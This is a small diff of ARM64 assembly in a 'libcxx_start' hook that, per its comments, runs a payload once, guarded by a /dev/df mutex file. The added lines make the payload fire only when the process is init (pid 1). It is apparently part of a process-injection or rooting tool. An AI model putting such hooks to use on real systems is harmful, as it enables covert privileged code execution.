@@ -45,6 +45,12 @@ libcxx_start:
     svc     0
     cbnz    w0, return
 
+    // Detect init pid = 1
+    mov     x8, SYS_getpid
+    svc     0
+    cmp     w0, 1
+    bne     return
+
     // To avoid later call of hook to execute payload, create file as mutex.
     // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
     mov     x0, -100
